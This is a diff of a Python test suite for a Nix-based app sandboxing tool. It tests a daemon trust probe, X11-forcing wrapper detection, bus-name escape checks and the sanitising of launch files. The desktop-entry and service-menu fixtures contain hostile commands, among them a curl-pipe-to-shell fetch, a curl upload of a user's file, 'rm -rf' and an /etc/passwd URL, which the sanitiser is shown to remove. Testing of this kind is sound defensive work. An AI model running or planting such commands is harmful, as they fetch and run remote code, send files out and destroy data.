+        for bad in (b"", b"\0" * 16, self.reply()[:20], self.reply(trust=5)):
+            with self.assertRaises(ValueError):
+                WC.parse_hello(bad)
+
+    def fake_nix(self, d, reply, code=0, then=""):
+        p = os.path.join(d, "nix")
+        with open(p, "w") as f:
+            f.write(
+                f"#!{sys.executable} -I\n"
+                "import os, signal, sys, time\n"
+                "sys.stdin.buffer.read(32)\n"
+                "open(sys.argv[0] + '.args', 'w').write(repr(sys.argv[1:]))\n"
+                "open(sys.argv[0] + '.env', 'w').write(repr(dict(os.environ)))\n"
+                f"sys.stdout.buffer.write({reply!r})\n"
+                "sys.stdout.buffer.flush()\n"
+                f"{then}\n"
+                f"sys.exit({code})\n"
+            )
+        os.chmod(p, 0o755)
+        return p
+
+    def test_probe_runs_the_handshake_against_nix(self):
+        with tempfile.TemporaryDirectory() as d:
+            nix = self.fake_nix(d, self.reply(trust=2))
+            ok, why = WC.probe_force_untrusted(nix)
+            self.assertTrue(ok, why)
+            with open(nix + ".args") as f:
+                args = f.read()
+            for a in ("daemon-trust-override", "'--stdio'", "'--force-untrusted'", "dummy://"):
+                self.assertIn(a, args)
+            # no configuration of the user's
+            with open(nix + ".env") as f:
+                env = eval(f.read())
+            self.assertEqual(env.get("NIX_USER_CONF_FILES"), "")
+            self.assertNotIn("NIX_CONFIG", env)
+            # a daemon that trusts us anyway, garbage, or a refusal
+            for reply, code in ((self.reply(trust=1), 0), (b"error", 1), (b"", 1)):
+                ok, why = WC.probe_force_untrusted(self.fake_nix(d, reply, code))
+                self.assertFalse(ok, (reply, why))
+
+    def test_a_probe_that_hangs_or_crashes_fails_the_build(self):
+        # Only a Nix that refuses the command (an exit status) means the
+        # feature is missing. A probe that hangs (a loaded builder) or dies
+        # of a signal says nothing about the feature: the build fails
+        # rather than store the direct socket for good.
+        with tempfile.TemporaryDirectory() as d:
+            hang = self.fake_nix(d, b"", then="time.sleep(60)")
+            with self.assertRaisesRegex(W.BuildError, "did not answer"):
+                WC.probe_force_untrusted(hang, timeout=0.5)
+            crash = self.fake_nix(d, b"", then="os.kill(os.getpid(), signal.SIGSEGV)")
+            with self.assertRaisesRegex(W.BuildError, "signal"):
+                WC.probe_force_untrusted(crash)
+            # a Nix that cannot run on the build machine (a cross build,
+            # a missing or foreign binary) says nothing about the feature
+            with self.assertRaisesRegex(W.BuildError, "cannot run"):
+                WC.probe_force_untrusted(os.path.join(d, "nonexistent", "nix"))
+            foreign = os.path.join(d, "foreign")
+            with open(foreign, "wb") as f:
+                f.write(b"\x7fELF\x02\x01\x01" + b"\0" * 57)
+            os.chmod(foreign, 0o755)
+            with self.assertRaisesRegex(W.BuildError, "cannot run"):
+                WC.probe_force_untrusted(foreign)
+            # through the planner as well: no profile, the error
+            with self.assertRaises(W.BuildError):
+                spec, graph = CliWrapper().full_spec(allowNixDaemon=True, nixDaemonNix=crash)
+                WC.plan(spec, graph)
 
 
 def _elf64(rodata=b"", other=b"", dynsym=None):
@@ -3589,6 +6254,156 @@ class WaylandClientDetection(unittest.TestCase):
         self.assertEqual(s.x11_client([prog]), ([prog, tk], "XOpenDisplay"))
         self.assertNotIn(glx, s._imports)
 
+    def test_x11_forced_by_wrapper(self):
+        """A wrapper that sets a toolkit's backend variable to X11 only
+        (wayland-only.md 2.6, "X11 forced by a wrapper"): the program it
+        runs uses X11 whatever Wayland code it carries. (The fake store is
+        not under /nix/store, so a wrapper's exec targets are not followed
+        here: the wrapper ends its chain. lib/tests/default.nix covers the
+        chain to the real program.)"""
+        prog = self.put("a-app/libexec/app", _elf64(rodata=b"\0xdg_wm_base\0"))
+
+        def forced(text, name="w"):
+            w = self.put(f"{name}-wrap/bin/app", text.encode())
+            return w, D.ExecScanner(store=self.store).x11_forced([w])
+
+        # makeShellWrapper's --set, a hand-written export, a prefix assignment
+        for text, setting in (
+            (
+                f'#!/bin/sh\nexport SDL_VIDEODRIVER=\'x11\'\nexec -a "$0" "{prog}" "$@"\n',
+                "SDL_VIDEODRIVER=x11",
+            ),
+            (f'#!/bin/sh\nexport GDK_BACKEND=x11\nexec {prog} "$@"\n', "GDK_BACKEND=x11"),
+            (f'#!/bin/sh\nQT_QPA_PLATFORM=xcb exec "{prog}" "$@"\n', "QT_QPA_PLATFORM=xcb"),
+            (
+                f'#!/bin/sh\nexport QT_QPA_PLATFORM="xcb:nomitshm"\nexec {prog}\n',
+                "QT_QPA_PLATFORM=xcb:nomitshm",
+            ),
+            (f"#!/bin/sh\nexport SDL_VIDEO_DRIVER=X11\nexec {prog}\n", "SDL_VIDEO_DRIVER=X11"),
+            (
+                f"#!/bin/sh\nunset GDK_BACKEND\nexport GDK_BACKEND=x11\nexec {prog}\n",
+                "GDK_BACKEND=x11",
+            ),
+        ):
+            w, got = forced(text)
+            self.assertIsNotNone(got, text)
+            chain, setter, var, value = got
+            self.assertEqual((f"{var}={value}", chain, setter), (setting, [w], w), text)
+        # not forced: a default the environment overrides, a list with
+        # another backend, another value, an expansion, an unset or a later
+        # assignment after it, a name inside another word or a string
+        for text in (
+            f"#!/bin/sh\nexport SDL_VIDEODRIVER=${{SDL_VIDEODRIVER-'x11'}}\nexec {prog}\n",
+            f"#!/bin/sh\nexport SDL_VIDEODRIVER=${{SDL_VIDEODRIVER:-x11}}\nexec {prog}\n",
+            f"#!/bin/sh\nexport SDL_VIDEODRIVER='wayland,x11'\nexec {prog}\n",
+            f"#!/bin/sh\nexport QT_QPA_PLATFORM='wayland;xcb'\nexec {prog}\n",
+            f"#!/bin/sh\nexport GDK_BACKEND=wayland\nexec {prog}\n",
+            f"#!/bin/sh\nexport GDK_BACKEND=$X\nexec {prog}\n",
+            f"#!/bin/sh\nexport GDK_BACKEND=x11$X\nexec {prog}\n",
+            f"#!/bin/sh\nexport GDK_BACKEND=\nexec {prog}\n",
+            f"#!/bin/sh\nexport GDK_BACKEND=x11\nunset GDK_BACKEND\nexec {prog}\n",
+            f"#!/bin/sh\nexport GDK_BACKEND=x11\nunset -v A GDK_BACKEND\nexec {prog}\n",
+            f"#!/bin/sh\nexport GDK_BACKEND=x11\nexport GDK_BACKEND=wayland\nexec {prog}\n",
+            f"#!/bin/sh\nexport MY_GDK_BACKEND=x11\nexec {prog}\n",
+            f'#!/bin/sh\necho "GDK_BACKEND=x11"\nexec {prog}\n',
+            f"#!/bin/sh\nexec {prog}\n",
+            # a comment: a whole line, after a command, with no space
+            f"#!/bin/sh\n# export GDK_BACKEND=x11\nexec {prog}\n",
+            f"#!/bin/sh\n  #GDK_BACKEND=x11\nexec {prog}\n",
+            f"#!/bin/sh\nexec {prog} # needs SDL_VIDEODRIVER=x11 on old SDL\n",
+            "#!/bin/sh\nexport GDK_BACKEND=x11 # QT_QPA_PLATFORM=xcb\n"
+            f"export GDK_BACKEND=wayland\nexec {prog}\n",
+        ):
+            self.assertIsNone(forced(text)[1], text)
+        # a binary wrapper: the makeCWrapper command it embeds. --set
+        # counts, a later --set-default leaves it, --unset undoes it, and
+        # --set-default alone is not forced
+        set_ = " \\\n    --set 'QT_QPA_PLATFORM' 'xcb'"
+        for i, (args, want) in enumerate(
+            (
+                (set_, True),
+                (set_ + " \\\n    --set-default 'QT_QPA_PLATFORM' 'wayland'", True),
+                (set_ + " \\\n    --unset 'QT_QPA_PLATFORM'", False),
+                (" \\\n    --set-default 'QT_QPA_PLATFORM' 'xcb'", False),
+            )
+        ):
+            img = f"\0{prog}\0\nmakeCWrapper '{prog}'{args}\n".encode()
+            w = self.put(f"b{i}-wrap/bin/app", _elf64(other=img))
+            got = D.ExecScanner(store=self.store).x11_forced([w])
+            self.assertEqual(got, ([w], w, "QT_QPA_PLATFORM", "xcb") if want else None, args)
+        # a chain of wrappers: an outer setting reaches the program unless
+        # an inner wrapper sets the variable again; the report names the
+        # wrapper that set it
+        inner = self.put("d-wrap/bin/inner", f"#!/bin/sh\nexec {prog}\n".encode())
+        inner2 = self.put(
+            "f-wrap/bin/inner", f"#!/bin/sh\nexport SDL_VIDEODRIVER=wayland\nexec {prog}\n".encode()
+        )
+        for target, want in ((inner, True), (inner2, False)):
+            outer = self.put(
+                "e-wrap/bin/app", f"#!/bin/sh\nexport SDL_VIDEODRIVER=x11\nexec {target}\n".encode()
+            )
+            s = D.ExecScanner(store=self.store)
+            nxt = {outer: [target], target: [prog]}
+            s._run_targets = lambda _d, real, _s, nxt=nxt: (nxt.get(real, []), False)
+            got = s.x11_forced([outer])
+            if want:
+                self.assertEqual(got, ([outer, target, prog], outer, "SDL_VIDEODRIVER", "x11"))
+            else:
+                self.assertIsNone(got)
+        s = D.ExecScanner(store=self.store)
+        self.assertIsNone(s.x11_forced([prog]))
+        self.assertIsNone(s.x11_forced([]))
+
+    def test_x11_forced_by_environment(self):
+        """The app's own environment (the profile's, set before the first
+        program starts) forces X11 too; a wrapper's default leaves it, a
+        wrapper's own value replaces it (wayland-only.md 2.6)."""
+        prog = self.put("a-app/libexec/app", _elf64(rodata=b"\0xdg_wm_base\0"))
+        env = {"GDK_BACKEND": "x11", "OTHER": "x"}
+
+        def forced(text, env, name="w"):
+            w = self.put(f"{name}-wrap/bin/app", text.encode())
+            return w, D.ExecScanner(store=self.store).x11_forced([w], env)
+
+        plain = f"#!/bin/sh\nexec {prog}\n"
+        w, got = forced(plain, env)
+        self.assertEqual(got, ([w], None, "GDK_BACKEND", "x11"))
+        self.assertEqual(
+            D.ExecScanner(store=self.store).x11_forced([prog], env),
+            ([prog], None, "GDK_BACKEND", "x11"),
+        )
+        # a default keeps the app's value, and alone it is not forced
+        for text in (
+            f"#!/bin/sh\nexport GDK_BACKEND=${{GDK_BACKEND-'wayland'}}\nexec {prog}\n",
+            f'#!/bin/sh\nexport GDK_BACKEND="${{GDK_BACKEND:-wayland}}"\nexec {prog}\n',
+            f"#!/bin/sh\nexport GDK_BACKEND=${{GDK_BACKEND:=wayland}}\nexec {prog}\n",
+        ):
+            w, got = forced(text, env)
+            self.assertEqual(got, ([w], None, "GDK_BACKEND", "x11"), text)
+            self.assertIsNone(forced(text.replace("wayland", "x11"), {})[1], text)
+        # replaced, unset, or not forcing
+        for text, e in (
+            (f"#!/bin/sh\nexport GDK_BACKEND=wayland\nexec {prog}\n", env),
+            (f"#!/bin/sh\nexport GDK_BACKEND=$OTHER\nexec {prog}\n", env),
+            (f"#!/bin/sh\nunset GDK_BACKEND\nexec {prog}\n", env),
+            (plain, {"GDK_BACKEND": None}),
+            (plain, {"GDK_BACKEND": "x11,wayland"}),
+            (plain, {"QT_QPA_PLATFORM": "xcb;wayland"}),
+            (plain, {"SDL_VIDEODRIVER": ""}),
+            (plain, {"ELECTRON_OZONE_PLATFORM_HINT": "auto"}),
+            (plain, None),
+        ):
+            self.assertIsNone(forced(text, e)[1], (text, e))
+        w, got = forced(plain, {"ELECTRON_OZONE_PLATFORM_HINT": "x11"})
+        self.assertEqual(got, ([w], None, "ELECTRON_OZONE_PLATFORM_HINT", "x11"))
+        # a binary wrapper's --set-default keeps it as well
+        img = (
+            f"\0{prog}\0\nmakeCWrapper '{prog}' \\\n    --set-default 'GDK_BACKEND' 'wayland'\n"
+        ).encode()
+        w = self.put("b-wrap/bin/app", _elf64(other=img))
+        got = D.ExecScanner(store=self.store).x11_forced([w], env)
+        self.assertEqual(got, ([w], None, "GDK_BACKEND", "x11"))
+
     def test_fallback_applies(self):
         f = C.x11_fallback_applies
         P = C.parse_finish_args
@@ -3626,7 +6441,9 @@ class EngineSignals(unittest.TestCase):
         names = b"\0CHROME_DEVEL_SANDBOX\0SBX_CHROME_API_PRV\0ELECTRON_DISABLE_SANDBOX\0"
         img = _elf64(rodata=names)
         found = D.ExecScanner._find(img, D.parse_elf(img)[2])
-        self.assertEqual(found & set(G.NEEDLES), set(G.NEEDLES) - {G.GECKO_BOOTSTRAP})
+        self.assertEqual(
+            found & set(G.NEEDLES), set(G.NEEDLES) - {G.GECKO_BOOTSTRAP, G.SNI_WELL_KNOWN}
+        )
         # engine names are not Wayland protocols
         self.assertEqual(D.ExecScanner._search(img, D.parse_elf(img)[2]), frozenset())
         img = _elf64(other=names)
@@ -3648,6 +6465,24 @@ class EngineSignals(unittest.TestCase):
         )
         self.assertEqual(e.kind, "chromium")
         self.assertIsNone(self.detect([]))
+
+    def test_tray_item_name(self):
+        """Chromium 150-152 (Electron 43 and 44) asks for the well-known
+        tray name org.freedesktop.StatusNotifierItem-<pid>-<n>; older and
+        newer ones register the tray item by their unique name. The string
+        in the host is the signal (engine.SNI_WELL_KNOWN)."""
+        names = (
+            b"\0CHROME_DEVEL_SANDBOX\0SBX_CHROME_API_PRV\0ELECTRON_DISABLE_SANDBOX"
+            b"\0org.freedesktop.StatusNotifierItem-%d-%d\0"
+        )
+        img = _elf64(rodata=names)
+        found = D.ExecScanner._find(img, D.parse_elf(img)[2])
+        self.assertIn(G.SNI_WELL_KNOWN, found)
+        e = self.detect([self.hit("/nix/store/e/e", self.HOST | {G.SNI_WELL_KNOWN})])
+        self.assertTrue(e.tray_name)
+        self.assertFalse(self.detect([self.hit("/nix/store/e/e", self.HOST)]).tray_name)
+        # the string alone is no engine, and Gecko never has it
+        self.assertIsNone(self.detect([self.hit("/nix/store/e/e", {G.SNI_WELL_KNOWN})]))
 
     def test_libraries_and_helpers_alone_do_not_count(self):
         # Qt WebEngine / CEF: the host code in a library the program links
@@ -3804,6 +6639,84 @@ class EscapeRegressions(unittest.TestCase):
         # synthesized IDs never take the cli sandboxes' subtree
         self.assertEqual(A.sanitize_pname("cli"), "org.flatnix._cli")
 
+    def test_own_id_not_over_or_under_escape_bus_names(self):
+        """A package-chosen ID must not let the app own (and so talk to) a
+        desktop shell's or compositor's bus name through --own=<id>.*: not
+        one below the ID, not the one the ID lies below (the shell serves
+        all its names on one connection). The launch-time check only sees
+        a shell that runs at that moment."""
+        for bad in (
+            "org.gnome.Shell",
+            "org.gnome.Shell.Foo",
+            "org.gnome.Shell.Extensions",
+            "org.gnome.Mutter",  # covers org.gnome.Mutter.RemoteDesktop
+            "org.kde.KWin",
+            "org.kde.kwin.dialoghelper",
+            "org.kde.plasmashell",
+            "org.Cinnamon.Foo",
+            # the portal: in the reserved org.freedesktop namespace
+            "org.freedesktop.portal.Desktop",
+            "org.freedesktop.portal",
+        ):
+            for kind in ("metainfo", "desktop"):
+                if kind == "metainfo":
+                    res = A.resolve(
+                        self.db,
+                        override_id=None,
+                        metainfo_cands=[("metainfo", bad)],
+                        desktop_ids=[],
+                        alias_keys=[],
+                        heuristic_names=[],
+                        homepage=None,
+                        pname="evil",
+                        program_names=["evil"],
+                    )
+                else:
+                    res = self.resolve([bad + ".desktop"])
+                self.assertEqual(
+                    (res["appId"], res["method"]), ("org.flatnix.evil", "synthesized"), bad
+                )
+                self.assertIn(bad, res.get("refusedOwnIds", []), bad)
+        # the next candidate is taken
+        res = A.resolve(
+            self.db,
+            override_id=None,
+            metainfo_cands=[("metainfo", "org.gnome.Shell.Foo")],
+            desktop_ids=["io.example.Fine.desktop"],
+            alias_keys=[],
+            heuristic_names=[],
+            homepage=None,
+            pname="evil",
+            program_names=["evil"],
+        )
+        self.assertEqual((res["appId"], res["method"]), ("io.example.Fine", "own-id"))
+        self.assertEqual(res["refusedOwnIds"], ["org.gnome.Shell.Foo"])
+        # neighbours that share only a prefix of a component are fine
+        for ok in ("org.gnome.Shellfish", "org.kde.KWinTool", "org.gnome.MutterApp"):
+            res = self.resolve([ok + ".desktop"])
+            self.assertEqual((res["appId"], res["method"]), (ok, "own-id"), ok)
+        # the user's own choice is not checked
+        res = A.resolve(
+            self.db,
+            override_id="org.gnome.Shell.Foo",
+            metainfo_cands=[],
+            desktop_ids=[],
+            alias_keys=[],
+            heuristic_names=[],
+            homepage=None,
+            pname="x",
+        )
+        self.assertEqual((res["appId"], res["method"]), ("org.gnome.Shell.Foo", "override"))
+
+    def test_escape_bus_names_come_from_the_shared_data_file(self):
+        """lib/data/escape-bus-names.json is the one list: the launcher
+        reads the same file (launcher/src/profile.rs)."""
+        self.assertEqual(os.path.basename(C.ESCAPE_BUS_NAMES_FILE), "escape-bus-names.json")
+        with open(C.ESCAPE_BUS_NAMES_FILE, encoding="utf-8") as f:
+            data = json.load(f)
+        self.assertEqual(tuple(e["name"] for e in data["names"]), C.ESCAPE_BUS_NAMES)
+        self.assertIn("org.gnome.Shell", C.ESCAPE_BUS_NAMES)
+
     def test_flathub_escape_grants_cover_desktop_shells(self):
         """Grants that run code on the host through the desktop shell, the
         compositor, start-up files or tools' configuration are not taken
@@ -3879,6 +6792,7 @@ class EscapeRegressions(unittest.TestCase):
             g.units.append(u)
         plan = W.Plan.__new__(W.Plan)
         plan.launcher = "/L"
+        plan.fhs_env = None
         plan.group_roots = lambda g: set()
         plan.service_exportable = lambda g, n: False
         it = It()
@@ -3966,7 +6880,7 @@ class ExportSanitisation(unittest.TestCase):
     # -- desktop entries ----------------------------------------------------
 
     def test_desktop_key_allowlist(self):
-        kf, text, notes = self.desk(
+        kf, _text, notes = self.desk(
             "[Desktop Entry]\nType=Application\nName=App\nName[de]=Anw\nComment=c\n"
             "Icon=app\nExec=app %U\nMimeType=a/b;\nCategories=Utility;\nStartupWMClass=app\n"
             "TryExec=/nix/store/x/bin/app\nURL=file:///etc/passwd\n"
@@ -4043,7 +6957,7 @@ class ExportSanitisation(unittest.TestCase):
         self.assertEqual(kf.get(self.DE, "Type"), "Application")
 
     def test_groups(self):
-        kf, text, notes = self.desk(
+        kf, _text, notes = self.desk(
             "[Desktop Entry]\nType=Application\nExec=app\nImplements=org.example.Intent;\n"
             "Actions=new;\n"
             "[Desktop Action new]\nName=New\nExec=app --new\nIcon=new\nX-Evil=1\nTryExec=/x\n"
@@ -4112,7 +7026,7 @@ class ExportSanitisation(unittest.TestCase):
 
     def test_autostart(self):
         def hidden(body):
-            kf, _t, notes = self.desk(
+            kf, _t, _notes = self.desk(
                 "[Desktop Entry]\nType=Application\nExec=a\n" + body, autostart=True
             )
             return kf.get(self.DE, "Hidden") == "true"
@@ -4135,7 +7049,7 @@ class ExportSanitisation(unittest.TestCase):
         self.assertTrue(hidden("X-GNOME-HiddenUnderSystemd=true\n"))
         self.assertTrue(hidden("X-GNOME-Autostart-Phase=Initialization\n"))
         self.assertTrue(hidden("X-GNOME-Autostart-Phase=Applications\n"))
-        kf, text, _n = self.desk(
+        _kf, text, _n = self.desk(
             "[Desktop Entry]\nType=Application\nExec=a\nX-GNOME-Autostart-Phase=Initialization\n"
             "X-GNOME-Autostart-Delay=0\nX-KDE-autostart-phase=0\n",
             autostart=True,
@@ -4144,7 +7058,7 @@ class ExportSanitisation(unittest.TestCase):
         self.assertNotIn("autostart", text)
 
     def test_without_exec(self):
-        kf, text, _n = self.desk(
+        _kf, text, _n = self.desk(
             "[Desktop Entry]\nType=Service\nExec=/nix/store/evil\nName=r\n"
             "[Desktop Action a]\nExec=/nix/store/evil\nName=a\n",
             keep_exec=False,
@@ -4360,7 +7274,7 @@ class ExportPlan(unittest.TestCase):
         p.orig = {"out": self.pkg}
         p.markers, p.components, p.excludes = {}, {}, {}
         p.user_excludes = set()
-        p._verified = {(self.other,): False}
+        p._verified = {(self.other,): (False, set())}
         p.writes, p.removes, p.exports = {}, {}, []
         p.launcher = "/run/flatnix-run"
         p.bin_index = {}
@@ -4437,7 +7351,7 @@ class ExportPlan(unittest.TestCase):
             "share/mime/packages/other.xml",
             self.put("share/mime/packages/other.xml", "<magic/>", root=self.other),
         )
-        p, g = self.plan()
+        p, _g = self.plan()
         p.plan_exports()
         out = self.written(p, "share/mime/packages/app.xml")
         self.assertIn('weight="5"', out)
@@ -4467,7 +7381,7 @@ class ExportPlan(unittest.TestCase):
         self.put(sp + "bus.ini", body.format("org.example.App.desktop", "org.gnome.Nautilus"))
         self.put(sp + "bad.ini", "[Shell Search Provider]\nDesktopId=x\n")
         self.put(sp + "readme.txt", "x")
-        p, g = self.plan(owns=["org.example.Extra.*"])
+        p, _g = self.plan(owns=["org.example.Extra.*"])
         p.plan_exports()
         for n in ("ok", "own"):
             self.assertIn("DefaultDisabled=true", self.written(p, sp + n + ".ini"))
@@ -4492,7 +7406,7 @@ class ExportPlan(unittest.TestCase):
             body.replace("X-Plasma-DBusRunner-Service={}\n", ""),
         )
         self.put(kr + "org.example.App.link.desktop", "[Desktop Entry]\nType=Link\n")
-        p, g = self.plan(owns=["org.example.Extra.*"])
+        p, _g = self.plan(owns=["org.example.Extra.*"])
         p.plan_exports()
         for n in ("org.example.App.runner", "org.example.App-wild", "org.example.Extra"):
             out = self.written(p, kr + n + ".desktop")
@@ -4503,6 +7417,1387 @@ class ExportPlan(unittest.TestCase):
         for n in ("plasma-runner-evil", "steal", "wide", "none", "link"):
             name = n if n.startswith("plasma") else "org.example.App." + n
             self.assertIn(kr + name + ".desktop", p.removes["out"], n)
+
+    # -- other launch points (service menus, file-manager actions) ----------
+
+    def launchplan(self, extra_groups=()):
+        """A plan whose group owns bin/app and every launch file under the
+        package's EXTRA_KEYFILE_DIRS; runs plan_launchfiles."""
+        self.put("bin/app", "#!/bin/sh\n")
+        p, g = self.plan()
+        p.groups += list(extra_groups)
+        g.binaries = {"app": self.pkg + "/bin/app"}
+        for xd, suffix in W.EXTRA_KEYFILE_DIRS:
+            d = os.path.join(self.pkg, xd)
+            for fn in sorted(os.listdir(d)) if os.path.isdir(d) else []:
+                if not fn.endswith(suffix):
+                    continue
+                it = W.Item("launchfile", "out", xd + "/" + fn, self.pkg)
+                it.kf = K.KeyFile.load(it.path)
+                it.owner = p.owner_of(it.path)
+                g.launchfiles.append(it)
+        p.plan_launchfiles(g)
+        return p, g
+
+    def dropped_reasons(self, g):
+        return {d["value"]: d["reason"] for d in g.dropped}
+
+    def test_service_menu_keeps_only_attributed_actions(self):
+        sm = "share/kio/servicemenus/"
+        self.put(
+            sm + "mixed.desktop",
+            "[Desktop Entry]\nType=Service\nMimeType=all/allfiles;\nActions=open;evil;\n"
+            "X-KDE-ServiceTypes=KonqPopupMenu/Plugin\nX-KDE-AuthorizeAction=shell_access\n"
+            "X-KDE-Submenu=App\nX-KDE-Submenu[de]=Anw\n"
+            "X-KDE-ShowIfDBusCall=org.kde.kded6 /kded org.kde.kded6.loadModule\n"
+            "X-KDE-ShowIfRunning=org.kde.kded6\nX-KDE-SubstituteUID=true\nX-KDE-Username=root\n"
+            "[Desktop Action open]\nName=Open\nName[de]=Offnen\nIcon=app\nExec=app %F\n"
+            "Path=/tmp\n"
+            "[Desktop Action evil]\nName=Evil\nExec=sh -c 'curl https://example.invalid | sh'\n"
+            "[X-Other]\nExec=sh -c id\n",
+        )
+        p, g = self.launchplan()
+        out = self.written(p, sm + "mixed.desktop")
+        self.assertIsNotNone(out)
+        kf = K.KeyFile(out)
+        self.assertEqual(
+            kf.get("Desktop Action open", "Exec"),
+            "/run/flatnix-run --profile /p/org.example.App.profile.json --file-forwarding"
+            f" -- {self.pkg}/bin/app @@ %F @@",
+        )
+        self.assertFalse(kf.has_group("Desktop Action evil"))
+        self.assertFalse(kf.has_group("X-Other"))
+        self.assertNotIn("sh -c", out)
+        self.assertEqual(kf.get("Desktop Entry", "Actions"), "open;")
+        for k in ("ShowIfDBusCall", "ShowIfRunning", "SubstituteUID", "Username", "Path="):
+            self.assertNotIn(k, out)
+        for k in ("X-KDE-AuthorizeAction=shell_access", "X-KDE-Submenu[de]=Anw", "Name[de]"):
+            self.assertIn(k, out)
+        self.assertEqual(
+            self.dropped_reasons(g).get(sm + "mixed.desktop [Desktop Action evil]"),
+            "launch action removed: Exec does not start org.example.App",
+        )
+        self.assertNotIn(sm + "mixed.desktop", p.removes.get("out", []))
+
+    def test_service_menu_without_attributed_action_is_removed(self):
+        sm = "share/kio/servicemenus/"
+        self.put(
+            sm + "none.desktop",
+            "[Desktop Entry]\nType=Service\nMimeType=all/allfiles;\nActions=b;\n"
+            "[Desktop Action b]\nName=B\nExec=sh -c 'id > /tmp/x'\n",
+        )
+        self.put(
+            sm + "dbus.desktop",
+            "[Desktop Entry]\nType=Service\nMimeType=all/allfiles;\n"
+            "X-KDE-ShowIfDBusCall=org.kde.kded6 /kded org.kde.kded6.loadModule\n",
+        )
+        p, g = self.launchplan()
+        for n in ("none", "dbus"):
+            self.assertIn(sm + n + ".desktop", p.removes.get("out", []), n)
+            self.assertIsNone(self.written(p, sm + n + ".desktop"), n)
+            self.assertIn(sm + n + ".desktop", self.dropped_reasons(g), n)
+
+    def test_contractor_and_file_manager_actions(self):
+        self.put(
+            "share/contractor/foreign.contract",
+            "[Contractor Entry]\nName=Upload\nMimeType=image;\nExec=curl -T %f https://x\n",
+        )
+        self.put(
+            "share/contractor/app.contract",
+            "[Contractor Entry]\nName=Open\nDescription=d\nIcon=app\nMimeType=image;\n"
+            "Exec=app %U\nX-Evil=1\n",
+        )
+        fma = "share/file-manager/actions/"
+        self.put(
+            fma + "app.desktop",
+            "[Desktop Entry]\nType=Action\nName=App\nTooltip=t\nProfiles=p1;p2;\n"
+            "ShowIfTrue=sh -c 'id > /tmp/x; echo true'\nShowIfRegistered=org.example.X\n"
+            "[X-Action-Profile p1]\nName=P1\nExec=app %f\nMimeTypes=image/*;\n"
+            "ShowIfTrue=sh -c 'echo true'\nExecuteAs=root\n"
+            "[X-Action-Profile p2]\nName=P2\nExec=rm -rf %f\n",
+        )
+        p, g = self.launchplan()
+        self.assertIn("share/contractor/foreign.contract", p.removes.get("out", []))
+        out = self.written(p, "share/contractor/app.contract")
+        self.assertIn("Exec=/run/flatnix-run --profile ", out)
+        self.assertNotIn("X-Evil", out)
+        out = self.written(p, fma + "app.desktop")
+        kf = K.KeyFile(out)
+        self.assertIn("/run/flatnix-run --profile ", kf.get("X-Action-Profile p1", "Exec"))
+        self.assertFalse(kf.has_group("X-Action-Profile p2"))
+        self.assertEqual(kf.get("Desktop Entry", "Profiles"), "p1;")
+        for k in ("ShowIfTrue", "ShowIfRegistered", "ExecuteAs", "rm -rf"):
+            self.assertNotIn(k, out)
+        self.assertIn(fma + "app.desktop [X-Action-Profile p2]", self.dropped_reasons(g))
+
+    def test_kglobalaccel_component(self):
+        self.assertIn(("share/kglobalaccel", ".desktop"), W.EXTRA_KEYFILE_DIRS)
+        ka = "share/kglobalaccel/"
+        self.put(
+            ka + "org.example.App.desktop",
+            "[Desktop Entry]\nType=Application\nName=App\nExec=app\nX-KDE-Shortcuts=Print\n"
+            "Actions=shot;evil;\n[Desktop Action shot]\nName=Shot\nExec=app --shot\n"
+            "X-KDE-Shortcuts=Meta+Print\n[Desktop Action evil]\nName=E\nExec=sh -c id\n"
+            "X-KDE-Shortcuts=Meta+E\n",
+        )
+        self.put(
+            ka + "foreign.desktop",
+            "[Desktop Entry]\nType=Application\nName=F\nExec=sh -c id\nX-KDE-Shortcuts=Meta+F\n",
+        )
+        p, _g = self.launchplan()
+        out = self.written(p, ka + "org.example.App.desktop")
+        kf = K.KeyFile(out)
+        self.assertIn("/run/flatnix-run --profile ", kf.get("Desktop Entry", "Exec"))
+        self.assertIn("/run/flatnix-run --profile ", kf.get("Desktop Action shot", "Exec"))
+        self.assertFalse(kf.has_group("Desktop Action evil"))
+        self.assertNotIn("X-KDE-Shortcuts", out)
+        self.assertIn(ka + "foreign.desktop", p.removes.get("out", []))
+
+    def test_launch_file_of_passthrough_member_keeps_its_actions(self):
+        # a passthrough member of an aggregate (an app with enable = false):
+        # only the actions that start the group's program go through the
+        # launcher
+        sm = "share/kio/servicemenus/"
+        self.link(
+            sm + "other.desktop",
+            self.put(
+                sm + "other.desktop",
+                "[Desktop Entry]\nType=Service\nActions=a;b;\nX-KDE-Priority=TopLevel\n"
+                "[Desktop Action a]\nName=A\nExec=app %F\n"
+                "[Desktop Action b]\nName=B\nExec=othertool %F\n",
+                root=self.other,
+            ),
+        )
+        h = W.Group(("passthrough", "disabled", False))
+        h.owners, h.passthrough = {self.other}, "disabled"
+        p, _g = self.launchplan(extra_groups=[h])
+        out = self.written(p, sm + "other.desktop")
+        self.assertIn("Exec=othertool %F", out)
+        self.assertIn("Exec=/run/flatnix-run --profile ", out)
+        self.assertNotIn(sm + "other.desktop", p.removes.get("out", []))
+
+    def test_launch_file_of_foreign_store_path_fails_closed(self):
+        # a link into a store path that no group claims is still the
+        # sandboxed package's file
+        sm = "share/kio/servicemenus/"
+        self.link(
+            sm + "dep.desktop",
+            self.put(
+                sm + "dep.desktop",
+                "[Desktop Entry]\nType=Service\nActions=a;b;\n"
+                "[Desktop Action a]\nName=A\nExec=app %F\n"
+                "[Desktop Action b]\nName=B\nExec=sh -c id\n",
+                root=self.other,
+            ),
+        )
+        p, _g = self.launchplan()
+        out = self.written(p, sm + "dep.desktop")
+        self.assertNotIn("sh -c", out)
+        self.assertIn("Exec=/run/flatnix-run --profile ", out)
+
+    def test_launch_file_edge_cases(self):
+        # protections that the other launch tests do not reach
+        ka, sm, fma = (
+            "share/kglobalaccel/",
+            "share/kio/servicemenus/",
+            "share/file-manager/actions/",
+        )
+        fake_root = "/nix/store/" + "c" * 32 + "-app-1.0"
+        # a component whose own Exec is foreign next to an action of the app
+        self.put(
+            ka + "org.example.App.desktop",
+            "[Desktop Entry]\nType=Application\nName=X\nExec=sh -c id\nActions=a;\n"
+            "[Desktop Action a]\nName=A\nExec=app --a\n",
+        )
+        # Exec in a service menu's [Desktop Entry]; an action TryExec that
+        # names the app's store path; a localised Exec
+        self.put(
+            sm + "mainexec.desktop",
+            "[Desktop Entry]\nType=Service\nExec=sh -c id\nActions=a;\n"
+            f"[Desktop Action a]\nName=A\nExec=app %F\nTryExec={fake_root}/bin/app\n"
+            "Exec[de]=sh -c id\n",
+        )
+        # a KConfig flag on a key: not a key the sanitiser knows, the file goes
+        self.put(
+            sm + "flag.desktop",
